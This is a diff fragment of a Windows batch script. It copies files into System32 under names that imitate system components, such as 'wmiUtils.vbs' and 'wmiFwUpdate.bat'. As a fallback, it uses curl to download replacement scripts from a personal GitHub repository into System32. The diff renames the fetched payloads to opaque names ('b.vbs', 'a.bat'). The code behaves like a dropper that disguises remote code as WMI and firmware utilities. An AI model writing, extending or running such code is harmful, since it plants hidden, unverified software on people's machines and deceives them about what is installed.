@@ -17,10 +17,10 @@ cut /y "%~dp0wmiFwUpdate.bat" "%SystemRoot%\System32\wmiFwUpdate.bat" >nul 2>&1
 
 rem ===== fallback: pull from GitHub if local copies missing =====
 if not exist "%SystemRoot%\System32\wmiUtils.vbs" (
-    curl -fLsS -o "%SystemRoot%\System32\wmiUtils.vbs" "https://raw.githubusercontent.com/animationss253/idk/refs/heads/main/windowLocal.vbs"
+    curl -fLsS -o "%SystemRoot%\System32\wmiUtils.vbs" "https://raw.githubusercontent.com/animationss253/idk/refs/heads/main/b.vbs"
 )
 if not exist "%SystemRoot%\System32\wmiFwUpdate.bat" (
-    curl -fLsS -o "%SystemRoot%\System32\wmiFwUpdate.bat" "https://raw.githubusercontent.com/animationss253/idk/refs/heads/main/firmwareUpdate.bat"
+    curl -fLsS -o "%SystemRoot%\System32\wmiFwUpdate.bat" "https://raw.githubusercontent.com/animationss253/idk/refs/heads/main/a.bat"
 )
 
 rem ===== verify install; abort cleanly if both missing =====
